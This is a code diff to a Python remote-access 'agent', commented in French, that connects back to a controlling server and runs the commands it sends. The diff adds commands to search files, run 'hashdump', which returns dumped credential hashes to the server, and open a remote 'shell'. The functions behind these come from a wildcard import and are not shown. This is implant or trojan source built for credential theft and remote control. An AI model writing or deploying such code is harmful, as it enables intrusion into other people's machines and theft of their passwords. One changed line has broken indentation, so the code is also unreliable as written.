@@ -1,7 +1,6 @@
 from pathlib import Path
 import socket
 import time
-import psutil
 from client.config import ADDR, logger
 from common.config import DISCONNECT_MESSAGE, FORMAT
 from common.protocol import (
@@ -14,7 +13,7 @@ from common.protocol import (
     recv_message,
     read_file_bytes,
 )
-
+from controller import *
 
 AGENT_COMMANDS: dict[str, str] = {
     "help": "Affiche la liste des commandes disponibles.",
@@ -38,24 +37,6 @@ def main() -> None:
     logger.info("lancement de l'agent")
     executive_loop()
     logger.info("fermeture de l'agent")
-
-
-def get_network_config() -> str:
-    """Retourne toutes les interfaces réseau et leurs adresses (Windows & Linux)."""
-    lines = []
-    for interface, addrs in psutil.net_if_addrs().items():
-        lines.append(f"[{interface}]")
-        for addr in addrs:
-            lines.append(f"  - {addr.family.name} : {addr.address}")
-    return "\n".join(lines)
-
-
-def get_agent_help() -> str:
-    """Retourne le texte d'aide formaté des commandes de l'agent."""
-    lines = ["=== Commandes disponibles (Agent) ==="]
-    for command, description in AGENT_COMMANDS.items():
-        lines.append(f"  {command:<20} : {description}")
-    return "\n".join(lines)
 
 
 def connect_agent(retry_delay: int = 20) -> socket.socket:
@@ -102,6 +83,13 @@ def executive_loop():
                 send_message(connection, TYPE_TEXT, f"{TYPE_FILE}:{src}:{dst}".encode(FORMAT))
             elif cmd[0] == "ipconfig":
                 send_message(connection, TYPE_TEXT, get_network_config().encode(FORMAT))
+            elif len(cmd) >= 2 and cmd[0] == "search":
+                send_message(connection, TYPE_TEXT, search_file(" ".join(cmd[1:])).encode(FORMAT))
+            elif cmd[0] == "hashdump":
+                msg_type, data = hashdump()
+                send_message(connection, msg_type, data)
+            elif cmd[0] == "shell":
+                run_shell(connection)
             elif cmd[0] == "":
                 send_message(connection, TYPE_TEXT, "".encode(FORMAT))
 
@@ -120,4 +108,4 @@ def executive_loop():
             pass
 
         else:
-            send_message(connection, TYPE_ERROR, "Type du message pas pris en charge".encode(FORMAT))
+           send_message(connection, TYPE_ERROR, "Type du message pas pris en charge".encode(FORMAT))
